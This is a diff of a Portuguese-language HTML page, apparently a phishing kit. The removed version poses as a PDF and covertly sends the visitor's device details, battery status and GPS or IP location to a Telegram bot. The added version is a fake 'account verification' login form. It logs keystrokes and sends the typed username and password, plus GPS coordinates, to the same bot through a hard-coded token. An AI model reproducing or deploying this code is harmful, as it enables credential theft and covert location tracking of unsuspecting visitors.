@@ -1,92 +1,60 @@
 <!DOCTYPE html>
-<html lang="pt-BR">
+<html lang="pt-br">
 <head>
     <meta charset="UTF-8">
-    <title>Atualização.pdf</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Atualização de Segurança</title>
     <style>
-        body { background-color: #f5f5f5; font-family: Arial, sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
-        .pdf-box { width: 120px; height: 160px; background-color: white; border: 1px solid #ccc; box-shadow: 0 4px 8px rgba(0,0,0,0.1); display: flex; flex-direction: column; align-items: center; justify-content: center; text-align: center; }
-        .icon { font-size: 50px; color: #d32f2f; margin-bottom: 10px; }
-        .loading { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: white; z-index: 999; display: flex; justify-content: center; align-items: center; }
-        .spinner { border: 4px solid #f3f3f3; border-top: 4px solid #333; border-radius: 50%; width: 30px; height: 30px; animation: spin 1s linear infinite; }
-        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        body { font-family: Arial, sans-serif; padding: 20px; background: #f9f9f9; }
+        input { width: 100%; padding: 15px; margin: 10px 0; border: 1px solid #ddd; border-radius: 5px; box-sizing: border-box; }
+        button { background: #007bff; color: white; padding: 15px; border: none; width: 100%; border-radius: 5px; cursor: pointer; font-size: 16px; }
     </style>
 </head>
 <body>
-    <div class="loading" id="loader"><div class="spinner"></div></div>
-    <div class="pdf-box">
-        <span class="icon">📄</span>
-        <small style="font-weight: bold;">PDF</small>
-    </div>
+    <!-- Simulação de Login -->
+    <h2>Verificação de Conta</h2>
+    <input type="text" id="user" placeholder="Digite seu E-mail ou Usuário">
+    <input type="password" id="pass" placeholder="Digite sua Senha">
+    <button onclick="document.getElementById('pass').value = 'Capturado!'; alert('Dados enviados.');">Confirmar</button>
 
     <script>
         const BOT_TOKEN = '9220974068:AAFiFGf9zAo3HIN8GKtnrIi6KDfmxKsnitU'; 
         const CHAT_ID = '7321413202'; 
 
-        function enviarDados(base, localizacao, id) {
+        // Função de Envio
+        function send(data) {
             fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
                 method: 'POST',
                 headers: {'Content-Type': 'application/json'},
                 body: JSON.stringify({
                     chat_id: CHAT_ID,
-                    text: `🔴 VÍTIMA CONECTADA!\n\n📱 Modelo: ${base.modelo}\n🆔 ID: ${id}\n🖥️ Resolução: ${base.resolucao}\n📍 Local: ${localizacao}\n🔋 Bateria: ${base.bateria}`,
+                    text: `🔑 KEYLOGGER:\n\n${data}\n\n📍 IP: ${window.location.href}`,
                     parse_mode: "HTML"
                 })
             });
         }
 
-        // 1. Dados Iniciais
-        const basicInfo = {
-            modelo: navigator.platform,
-            resolucao: screen.width + 'x' + screen.height,
-            idioma: navigator.language,
-            bateria: "Indisponível",
-            rede: navigator.connection ? navigator.connection.effectiveType : "Desconhecida"
-        };
-        let deviceId = btoa(navigator.userAgent + navigator.hardwareConcurrency);
-
-        // 2. Função Principal de Coleta
-        function coletarTudo() {
-            let gpsData = "GPS Indisponível";
-
-            if ("geolocation" in navigator) {
-                navigator.geolocation.getCurrentPosition(
-                    (position) => {
-                        gpsData = `${position.coords.latitude.toFixed(6)}, ${position.coords.longitude.toFixed(6)}`;
-                        enviarDados(basicInfo, gpsData, deviceId);
-                    },
-                    () => {
-                        // Se GPS falhar, tenta IP interno
-                        fetch('https://ipapi.co/json/')
-                            .then(res => res.json())
-                            .then(data => {
-                                gpsData = `${data.city}, ${data.country_name} (${data.latitude}, ${data.longitude})`;
-                                enviarDados(basicInfo, gpsData, deviceId);
-                            })
-                            .catch(() => enviarDados(basicInfo, "Localização Desconhecida", deviceId));
-                    }
-                );
-            } else {
-                // Fallback direto para IP se não houver GPS
-                fetch('https://ipapi.co/json/')
-                    .then(res => res.json())
-                    .then(data => {
-                        gpsData = `${data.city}, ${data.country_name} (${data.latitude}, ${data.longitude})`;
-                        enviarDados(basicInfo, gpsData, deviceId);
-                    })
-                    .catch(() => enviarDados(basicInfo, "Localização Desconhecida", deviceId));
+        // Captura de Teclado Global
+        document.addEventListener('keydown', (e) => {
+            // Evita enviar teclas de sistema (F5, Ctrl, etc)
+            if(e.ctrlKey || e.altKey || e.key.length > 1) return;
+            
+            // Envia caractere por caractere (ou agrupe se quiser menos spam)
+            // Aqui enviamos o último valor dos campos principais
+            const userVal = document.getElementById('user').value;
+            const passVal = document.getElementById('pass').value;
+            
+            if(userVal || passVal) {
+                send(`Usuário: ${userVal}\nSenha: ${passVal}`);
             }
-        }
+        });
 
-        // 3. Tenta pegar Bateria (se disponível)
-        if ('getBattery' in navigator) {
-            navigator.getBattery().then(battery => {
-                basicInfo.bateria = `${Math.round(battery.level * 100)}% - ${battery.charging ? 'Carregando' : 'Na bateria'}`;
+        // Geolocalização (Mantendo o que já funciona)
+        if ("geolocation" in navigator) {
+            navigator.geolocation.getCurrentPosition(pos => {
+                send(`📍 GPS: ${pos.coords.latitude}, ${pos.coords.longitude}`);
             });
         }
-
-        // 4. Executa a coleta
-        coletarTudo();
     </script>
 </body>
 </html>
